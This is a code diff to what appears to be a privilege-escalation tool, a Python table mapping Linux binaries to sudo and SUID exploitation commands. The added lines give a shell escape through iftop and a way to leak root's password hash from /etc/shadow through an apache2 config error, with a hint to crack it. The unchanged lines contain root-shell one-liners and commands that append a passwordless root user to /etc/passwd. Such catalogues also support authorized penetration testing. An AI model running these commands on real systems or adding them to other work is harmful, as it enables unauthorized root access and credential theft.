@@ -79,6 +79,8 @@ GTFOBINS: dict[str, dict[str, str]] = {
     "zip": {"sudo": "TF=$(mktemp -u); sudo {p} $TF /etc/hosts -T -TT 'sh #'"},
     "env": {"sudo": "sudo {p} /bin/sh", "suid": "{p} /bin/sh -p"},
     "nmap": {"sudo": "TF=$(mktemp); echo 'os.execute(\"/bin/sh\")' > $TF; sudo {p} --script=$TF"},
+    "iftop": {"sudo": "sudo {p}", "suid": "{p}"},
+    "apache2": {"sudo": "sudo {p} -f /etc/shadow"},
     "cp": {"suid": "# write primitive: overwrite a root-owned file, e.g. forge /etc/passwd then su"},
     "tee": {"sudo": "echo 'hacker::0:0::/root:/bin/sh' | sudo {p} -a /etc/passwd"},
     "dd": {"sudo": "echo 'hacker::0:0::/root:/bin/sh' | sudo {p} of=/etc/passwd oflag=append conv=notrunc"},
@@ -164,7 +166,7 @@ GTFOBINS: dict[str, dict[str, str]] = {
 # shell-spawning payload, so they are shells, not write primitives.
 WRITE_PRIMITIVE = {"cp", "tee", "dd"}
 READ_PRIMITIVE = {"cat", "head", "tail", "base64", "base32", "xxd", "od", "hexdump",
-                  "sort", "grep", "strings", "tac", "nl", "cut"}
+                  "sort", "grep", "strings", "tac", "nl", "cut", "apache2"}
 
 # Binaries that need an interactive follow-up keystroke after the command runs.
 HINTS = {
@@ -179,6 +181,8 @@ HINTS = {
     "psql": "at the prompt, type:  \\! /bin/sh",
     "tclsh": "at the % prompt, type:  exec /bin/sh <@stdin >@stdout 2>@stderr",
     "ftp": "at the ftp> prompt, type:  !/bin/sh",
+    "iftop": "once iftop is running, press  !  then type:  /bin/sh",
+    "apache2": "the config 'syntax error' leaks the file's FIRST line — for /etc/shadow that's root's hash; crack it",
 }
 
 
